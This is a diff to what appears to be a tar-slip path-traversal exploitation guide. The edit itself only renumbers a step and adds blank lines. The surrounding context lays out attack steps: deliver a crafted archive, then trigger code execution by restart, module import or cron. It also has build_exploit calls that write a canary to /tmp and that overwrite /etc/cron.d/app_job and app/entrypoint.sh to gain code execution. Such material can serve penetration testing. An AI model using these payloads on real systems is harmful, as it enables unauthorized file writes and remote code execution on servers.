@@ -43,7 +43,7 @@ build_exploit(
 
 1. **Deliver archive** via app's normal file-handling interface.
 
-5. **Trigger code execution.** Restart app, import module, or wait for scheduler/cron.
+2. **Trigger code execution.** Restart app, import module, or wait for scheduler/cron.
 
 ## Example Requests and Responses
 
@@ -80,12 +80,14 @@ grep -rn "extractall\|\.extract(" --include="*.py" /path/to/code
 ## Validation and Impact Demonstration
 
 **CONFIRM** — Verify write primitive:
+
 ```python
 build_exploit("../../tmp/tarslip_canary.txt", "tarslip_confirmed")
 # Upload archive, check /tmp/tarslip_canary.txt on server
 ```
 
 **EXPLOIT** — Escalate to code execution:
+
 ```python
 # Linux: overwrite cron script
 build_exploit("../../etc/cron.d/app_job",
@@ -101,6 +103,7 @@ build_exploit("../../app/entrypoint.sh",
 ```
 
 **POC** — Demonstrate impact w/o payload:
+
 ```python
 import datetime
 build_exploit("../../tmp/poc_tarslip.txt",
